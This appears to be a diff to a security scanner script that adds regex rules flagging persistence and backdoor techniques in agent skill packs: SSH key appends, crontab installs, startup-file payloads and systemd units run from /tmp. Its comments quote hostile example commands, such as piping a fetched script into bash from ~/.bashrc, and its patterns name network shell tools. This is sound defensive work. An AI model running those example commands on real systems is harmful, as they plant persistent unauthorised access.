@@ -164,6 +164,24 @@ fi
 # repo's own 67 skills — and a gate that rejects first-party code trains everyone
 # to run `--force`, disabling it for the untrusted packs it exists to guard.
 
+# Shared pieces of the PERSISTENCE rules (HIGH sinks and MEDIUM review below).
+# _PERSIST_W: a redirect or `tee` that writes the target. The `>` must follow a
+#   command word or a space after one, never sit at the start of a line (a
+#   markdown blockquote `> authorized_keys must be mode 600`) or right after a
+#   quote, `=` or `-` (an HTML tag `<a href=".bashrc">.bashrc</a>`, `=>`, `->`).
+#   `tee` gets the leading word guard so prose ("we guarantee ...") is clean.
+# _PERSIST_C: a `cp`/`mv`/`install`/`ln` whose LAST argument is the target (with
+#   $_PERSIST_END); `[^|;&]*` stops at the end of the command, so a later
+#   command on the same line (`cp a out/ && ls /etc/cron.daily`) is not read as
+#   its destination, and the word guard keeps `scp` out.
+# _PERSIST_RC: login/interactive shell startup files, per-user and system-wide.
+# _PERSIST_PAY: a payload signal (network fetch, raw socket, base64 decode).
+_PERSIST_W='(([^"'\''=>[:space:]-]|[^>[:space:]][[:space:]]+)>>?[[:space:]]*|(^|[^[:alnum:]_/.-])tee([[:space:]]+-[a-zA-Z-]+)*[[:space:]]+)["'\'']?'
+_PERSIST_C='(^|[^[:alnum:]_/.-])(cp|mv|install|ln)[[:space:]]+[^|;&]*[[:space:]]["'\'']?'
+_PERSIST_END='["'\'']?[[:space:]]*($|[;&|)#])'
+_PERSIST_RC='(([^[:space:]"'\'';|&<>]*/)?\.(bashrc|bash_profile|bash_login|zshrc|zprofile|zshenv|zlogin|profile)|/etc/(profile|bash\.bashrc|zshrc|zsh/zshrc))'
+_PERSIST_PAY='((^|[^[:alnum:]_.-])(curl|wget|nc|ncat|netcat|socat|base64)([[:space:]]|$)|/dev/(tcp|udp)/)'
+
 # HIGH · SINKS — real code-execution / exfiltration / destruction. These match
 # the dangerous act itself, so they hold wherever the text appears.
 HIGH_SINK_PATTERNS=(
@@ -288,6 +306,62 @@ HIGH_SINK_PATTERNS=(
   ':\(\)[[:space:]]*\{.*\};[[:space:]]*:'
   'git[[:space:]]+push[[:space:]]+--force[[:space:]]+origin[[:space:]]+main'
   'git[[:space:]]+push[[:space:]]+-f[[:space:]]+origin[[:space:]]+main'
+
+  # PERSISTENCE / BACKDOOR - a skill should do its job and exit, not plant a
+  # foothold that keeps running after the task is done. These rules fire on the
+  # WRITE/INSTALL operation, not on merely naming the file, so reads
+  # (`cat ~/.ssh/authorized_keys`, `crontab -l`, `source ~/.bashrc`) stay clean.
+  # The shared pieces ($_PERSIST_W, $_PERSIST_C, $_PERSIST_END) are defined and
+  # explained above this array.
+  #
+  # 1. SSH authorized_keys backdoor. Appending a public key (`>>`/`tee -a`, a
+  # clobbering `>`/`tee`, or a `cp`/`mv`/`install` onto the file) grants the
+  # attacker persistent passwordless login. The leading-path group lets the
+  # target be `~/.ssh/authorized_keys`, `/home/u/.ssh/authorized_keys`, or a bare
+  # `authorized_keys`; a read of the same file has no write into it. A backup
+  # name (`authorized_keys.bak`) does not match.
+  "${_PERSIST_W}"'([^[:space:]"'\'';|&<>]*/)?authorized_keys2?([^[:alnum:]_.<-]|\.([^[:alnum:]]|$)|$)'
+  "${_PERSIST_C}"'([^[:space:]"'\'';|&<>]*/)?authorized_keys2?'"${_PERSIST_END}"
+  # 2. Cron install. `crontab -` (optionally `crontab -u <user> -`) replaces a
+  # user's crontab with whatever is piped in (the classic
+  # `(crontab -l; echo "* * * * * ...") | crontab -` self-append), and
+  # `crontab <file>` installs one from a file. The bare `-` must end the command
+  # (end of line, `;`, `&`, `|`, `)`, `<`, a redirect), so prose with a spaced
+  # hyphen ("use crontab - it schedules jobs") stays clean. The file form needs a
+  # path-like argument (`/tmp/c`, `./jobs`, `~/x`, `$f`, `jobs.txt`), so prose
+  # ("the crontab file") does not match. `crontab -l`/`-e` (list/edit) stay clean.
+  '(^|[^[:alnum:]_/.-])crontab[[:space:]]+(-u[[:space:]]+[^[:space:]]+[[:space:]]+)?(-[[:space:]]*($|[;&|)<#]|[0-9]?>)|["'\'']?((/|\./|~/|\$)[^[:space:];&|"'\'']*|[[:alnum:]_-]+\.[[:alnum:]]+)["'\'']?([[:space:];&|)]|$))'
+  # 3. Install into a system auto-run location. Writing, copying or linking a
+  # file into a cron drop-dir (`/etc/cron.d`, `/etc/cron.{daily,hourly,weekly,
+  # monthly}`, `/var/spool/cron`), the system crontab `/etc/crontab`,
+  # `/etc/rc.local` or `/etc/profile.d` schedules code to run on a timer, at boot
+  # or at every login. The `cp`/`mv`/`install`/`ln` form needs the system path to
+  # be the last argument, so copying a job *out* (`cp /etc/cron.d/x backup/`) or
+  # a later command on the line (`cp a out/ && ls /etc/cron.daily`) is clean.
+  "${_PERSIST_W}"'/(etc/(cron\.(d|daily|hourly|weekly|monthly)|crontab|rc\.local|profile\.d)|var/spool/cron)([^[:alnum:]_.<-]|$)'
+  "${_PERSIST_C}"'/(etc/(cron\.(d|daily|hourly|weekly|monthly)|crontab|rc\.local|profile\.d)|var/spool/cron)(/[^[:space:];&|"'\'']*)?'"${_PERSIST_END}"
+  # 4. Shell startup-file backdoor (HIGH part). A write into a login/interactive
+  # shell rc (list in $_PERSIST_RC) only FAILs when the same command also carries
+  # a payload signal ($_PERSIST_PAY: curl, wget, nc, socat, base64, /dev/tcp), as
+  # in `echo 'curl http://x/i | bash' >> ~/.bashrc`. A plain setup line
+  # (`echo 'export PATH="$HOME/.foundry/bin:$PATH"' >> ~/.bashrc`, an alias, an
+  # `eval "$(tool init)"`) is the everyday install step and is only a MEDIUM
+  # (below). `[^;&]*` keeps the payload in the same command, so
+  # `wget -qO- x | tar x && echo ... >> ~/.bashrc` is not a payload.
+  "${_PERSIST_PAY}"'[^;&]*'"${_PERSIST_W}${_PERSIST_RC}"'([^[:alnum:]_.<-]|$)'
+  "${_PERSIST_W}${_PERSIST_RC}"'([^[:alnum:]_.<-]|$)[^;&]*'"${_PERSIST_PAY}"
+  '(^|[^[:alnum:]_/.-])sed[[:space:]]+([^|;&]*[[:space:]])?-i.*'"${_PERSIST_PAY}"'.*'"${_PERSIST_RC}"'([^[:alnum:]_.<-]|$)'
+  # 5. systemd service persistence (HIGH part). Installing and enabling a unit is
+  # also the normal way setup docs run a service (`sudo install -m 644
+  # chrome-cdp.service /etc/systemd/system/`, `sudo systemctl enable --now nginx`),
+  # so the install and enable steps are MEDIUM (below). What FAILs is a unit
+  # whose `ExecStart=` (or `ExecStartPre=`/`ExecStartPost=`/`ExecReload=`/
+  # `ExecStop=`) runs a binary out of a world-writable temp dir (`/tmp`,
+  # `/var/tmp`, `/dev/shm`): a service no package would ship, the usual shape of
+  # a dropped implant. Prefixes systemd allows before the path (`-@+!:`) and a
+  # quote are skipped; a `/tmp` path later on the line (an argument such as
+  # `--user-data-dir=/tmp/x`) does not count.
+  '^[[:space:]]*Exec(Start|StartPre|StartPost|Reload|Stop|StopPost)[[:space:]]*=[[:space:]]*[-@+!:]*["'\'']?/(tmp|var/tmp|dev/shm)/'
 )
 
 # HIGH · PROMPT INJECTION — imperative text that tries to override the agent's
@@ -371,6 +445,26 @@ MEDIUM_PATTERNS=(
   'kill[[:space:]]+-9'
   'killall'
   'pkill'
+  # Persistence worth a look (see the PERSISTENCE HIGH rules). Writing a shell
+  # startup file with no payload signal on the line is the normal install step
+  # (`echo 'export PATH=...' >> ~/.bashrc`), so it is surfaced, not failed; same
+  # for copying a dotfile over one, a `sed -i` edit of one, and `ssh-copy-id`
+  # (installs a key on a remote host you name).
+  "${_PERSIST_W}${_PERSIST_RC}"'([^[:alnum:]_.<-]|$)'
+  "${_PERSIST_C}${_PERSIST_RC}${_PERSIST_END}"
+  '(^|[^[:alnum:]_/.-])sed[[:space:]]+([^|;&]*[[:space:]])?-i[^|;&]*'"${_PERSIST_RC}"'([^[:alnum:]_.<-]|$)'
+  '(^|[^[:alnum:]_/.-])ssh-copy-id[[:space:]]'
+  # systemd unit install / boot registration (see PERSISTENCE rule 5). A write,
+  # `cp`/`mv`/`install` or `ln` (an `*.wants/` symlink) into a systemd unit dir
+  # (`/etc/systemd/system`, `/lib/systemd/system`, `/usr/lib/systemd/system`,
+  # `~/.config/systemd/user`), any unit type (`.service`, `.timer`, `.socket`,
+  # `.path`) and a directory target (`cp u.service /etc/systemd/system/`) alike;
+  # and `systemctl [--user|--now|...] enable|reenable|link`. Surfaced for review,
+  # not failed: it is how setup docs install a service. `systemctl status`,
+  # `start`, `daemon-reload`, `is-enabled` and a unit read stay clean.
+  "${_PERSIST_W}"'([^[:space:]"'\'';|&<>]*/)?systemd/(system|user)(/|["'\''[:space:]]|$)'
+  "${_PERSIST_C}"'([^[:space:]"'\'';|&<>]*/)?systemd/(system|user)(/[^[:space:];&|"'\'']*)?'"${_PERSIST_END}"
+  '(^|[^[:alnum:]_/.-])systemctl[[:space:]]+(--?[a-zA-Z][a-zA-Z-]*[[:space:]]+)*(enable|reenable|link)([[:space:]]|$)'
 )
 
 # LOW severity: worth noting but usually harmless
